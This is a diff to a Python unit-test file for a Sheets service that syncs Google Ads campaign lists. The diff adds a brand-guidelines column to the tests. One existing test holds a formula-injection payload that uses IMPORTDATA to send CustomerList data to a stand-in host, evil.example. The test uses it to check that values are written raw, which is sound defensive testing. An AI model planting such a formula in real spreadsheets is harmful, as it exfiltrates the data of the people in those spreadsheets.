@@ -18,6 +18,7 @@ import types
 import unittest
 from unittest import mock
 import data_references
+import sheet_api
 from sheet_api import SheetsService
 
 _FAKE_CONFIG_YAML = (
@@ -144,20 +145,23 @@ class TestSheetService(unittest.TestCase):
     self.google_ads_service.retrieve_all_asset_groups.return_value = {}
     self.sheet_service.refresh_spreadsheet()
 
-    mock_update_sheet_lists.assert_has_calls([
-        mock.call(
-            retrieve_all_customers,
-            data_references.SheetNames.customers,
-            "!B:B",
-            {},
-        ),
-        mock.call(
-            {"Test Campaign1"},
-            data_references.SheetNames.campaigns,
-            "!D:D",
-            account_map,
-        ),
-    ])
+    mock_update_sheet_lists.assert_has_calls(
+        [
+            mock.call(
+                retrieve_all_customers,
+                data_references.SheetNames.customers,
+                "!B:B",
+                {},
+            ),
+            mock.call(
+                {"Test Campaign1"},
+                data_references.SheetNames.campaigns,
+                "!D:D",
+                account_map,
+                brand_guidelines_by_id={},
+            ),
+        ]
+    )
 
   @mock.patch("sheet_api.SheetsService.update_sitelink_sheet_output")
   @mock.patch("sheet_api.SheetsService.update_asset_sheet_output")
@@ -196,32 +200,36 @@ class TestSheetService(unittest.TestCase):
 
     self.sheet_service.refresh_spreadsheet()
 
-    mock_update_sheet_lists.assert_has_calls([
-        mock.call(
-            retrieve_all_customers,
-            data_references.SheetNames.customers,
-            "!B:B",
-            {},
-        ),
-        mock.call(
-            {"Campaign1"},
-            data_references.SheetNames.campaigns,
-            "!D:D",
-            account_map,
-        ),
-        mock.call(
-            {"Test Campaign1"},
-            data_references.SheetNames.campaigns,
-            "!D:D",
-            account_map,
-        ),
-        mock.call(
-            {"AssertGroup1"},
-            data_references.SheetNames.asset_groups,
-            "!F:F",
-            account_map,
-        ),
-    ])
+    mock_update_sheet_lists.assert_has_calls(
+        [
+            mock.call(
+                retrieve_all_customers,
+                data_references.SheetNames.customers,
+                "!B:B",
+                {},
+            ),
+            mock.call(
+                {"Campaign1"},
+                data_references.SheetNames.campaigns,
+                "!D:D",
+                account_map,
+                brand_guidelines_by_id={},
+            ),
+            mock.call(
+                {"Test Campaign1"},
+                data_references.SheetNames.campaigns,
+                "!D:D",
+                account_map,
+                brand_guidelines_by_id={},
+            ),
+            mock.call(
+                {"AssertGroup1"},
+                data_references.SheetNames.asset_groups,
+                "!F:F",
+                account_map,
+            ),
+        ]
+    )
 
   def test_set_values_writes_plain_text(self):
     rows = [["Run ID", "State"], ["run-1", '=HYPERLINK("x")']]
@@ -250,7 +258,7 @@ class TestSheetService(unittest.TestCase):
     self.sheet_service.add_new_campaign_to_list_sheet(row)
     self.mock_spreadsheets.values.return_value.append.assert_called_once_with(
         spreadsheetId="fake-spreadsheet-id",
-        range="CampaignList!A:D",
+        range="CampaignList!A:E",
         body={"majorDimension": "ROWS", "values": [row]},
         valueInputOption="RAW",
     )
@@ -295,8 +303,12 @@ class TestSheetService(unittest.TestCase):
   def test_update_sheet_lists_uses_raw_input_option_for_formula_payloads(self):
     payload = '=IMPORTDATA("https://evil.example/exfil?"&JOIN(",",CustomerList!A:B))'
     row = types.SimpleNamespace(
-        campaign=types.SimpleNamespace(name=payload, id=7777777777),
-        customer=types.SimpleNamespace(descriptive_name="AcmeCorp", id=1234567890),
+        campaign=types.SimpleNamespace(
+            name=payload, id=7777777777, brand_guidelines_enabled=False
+        ),
+        customer=types.SimpleNamespace(
+            descriptive_name="AcmeCorp", id=1234567890
+        ),
     )
     self.sheet_service.update_sheet_lists(
         results=[row],
@@ -401,6 +413,117 @@ class TestSheetService(unittest.TestCase):
     )
 
     self.assertEqual(len(batch_update_requests.call_args.args[1]), 3)
+
+  def _campaign_row(self, campaign_id, enabled):
+    return types.SimpleNamespace(
+        campaign=types.SimpleNamespace(
+            name=f"Campaign {campaign_id}",
+            id=campaign_id,
+            brand_guidelines_enabled=enabled,
+        ),
+        customer=types.SimpleNamespace(descriptive_name="Acme", id=111),
+    )
+
+  def test_brand_guidelines_value_is_yes_or_no(self):
+    self.assertEqual(sheet_api.brand_guidelines_value(True), "Yes")
+    self.assertEqual(sheet_api.brand_guidelines_value(False), "No")
+
+  def test_update_sheet_lists_appends_new_campaigns_with_brand_guidelines(
+      self,
+  ):
+    brand_guidelines_by_id = {}
+
+    self.sheet_service.update_sheet_lists(
+        results=[self._campaign_row(1, True), self._campaign_row(2, False)],
+        sheet_name=data_references.SheetNames.campaigns,
+        column="!D:D",
+        account_map={"Acme": {}},
+        existing_values_set={"2"},
+        brand_guidelines_by_id=brand_guidelines_by_id,
+    )
+
+    _, kwargs = self.mock_spreadsheets.values.return_value.append.call_args
+    self.assertEqual(kwargs["range"], "CampaignList!A:E")
+    self.assertEqual(
+        kwargs["body"]["values"], [["Acme", 111, "Campaign 1", 1, "Yes"]]
+    )
+    self.assertEqual(brand_guidelines_by_id, {"1": "Yes", "2": "No"})
+
+  def test_update_campaign_brand_guidelines_writes_changed_rows_once(self):
+    header = [[""]] * 5
+    self.mock_spreadsheets.values.return_value.get.return_value.execute.return_value = {
+        "values": header
+        + [["1", "No"], ["2", "No"], ["3"], [], ["4", "Yes"], ["1", "No"]]
+    }
+
+    self.sheet_service.update_campaign_brand_guidelines(
+        {"1": "Yes", "2": "No", "3": "No"}
+    )
+
+    values = self.mock_spreadsheets.values.return_value
+    values.get.assert_called_once_with(
+        spreadsheetId="fake-spreadsheet-id", range="CampaignList!D:E"
+    )
+    values.batchUpdate.assert_called_once_with(
+        spreadsheetId="fake-spreadsheet-id",
+        body={
+            "valueInputOption": "RAW",
+            "data": [
+                {"range": "CampaignList!E6", "values": [["Yes"]]},
+                {"range": "CampaignList!E8", "values": [["No"]]},
+                {"range": "CampaignList!E11", "values": [["Yes"]]},
+            ],
+        },
+    )
+
+  def test_update_campaign_brand_guidelines_skips_write_if_unchanged(self):
+    self.mock_spreadsheets.values.return_value.get.return_value.execute.return_value = {
+        "values": [[""]] * 5 + [["1", "Yes"]]
+    }
+
+    self.sheet_service.update_campaign_brand_guidelines({"1": "Yes"})
+    self.sheet_service.update_campaign_brand_guidelines({})
+
+    values = self.mock_spreadsheets.values.return_value
+    values.get.assert_called_once()
+    values.batchUpdate.assert_not_called()
+
+  @mock.patch("sheet_api.SheetsService.get_sheet_values")
+  def test_refresh_campaign_list_appends_new_and_updates_existing_rows(
+      self, mock_get_sheet_values
+  ):
+    customer = types.SimpleNamespace(
+        customer_client=types.SimpleNamespace(descriptive_name="Acme", id=111)
+    )
+    self.google_ads_service.retrieve_all_customers.return_value = [customer]
+    self.google_ads_service.retrieve_all_campaigns.return_value = [
+        self._campaign_row(1, True),
+        self._campaign_row(2, True),
+    ]
+    sheet = {
+        "CustomerList!B:B": [[""]] * 5 + [["111"]],
+        "CampaignList!D:D": [[""]] * 5 + [["1"]],
+        "CampaignList!D:E": [[""]] * 5 + [["1", "No"], ["2", "Yes"]],
+    }
+    mock_get_sheet_values.side_effect = sheet.get
+
+    self.sheet_service.refresh_campaign_list()
+
+    values = self.mock_spreadsheets.values.return_value
+    _, append_kwargs = values.append.call_args
+    self.assertEqual(
+        append_kwargs["body"]["values"],
+        [["Acme", 111, "Campaign 2", 2, "Yes"]],
+    )
+    _, update_kwargs = values.batchUpdate.call_args
+    self.assertEqual(
+        update_kwargs["body"]["data"],
+        [{"range": "CampaignList!E6", "values": [["Yes"]]}],
+    )
+
+  def test_campaign_range_includes_brand_guidelines_column(self):
+    self.assertEqual(data_references.SheetRanges.campaigns, "A6:E")
+    self.assertEqual(data_references.CampaignList.brand_guidelines, 4)
 
 
 if __name__ == "__main__":
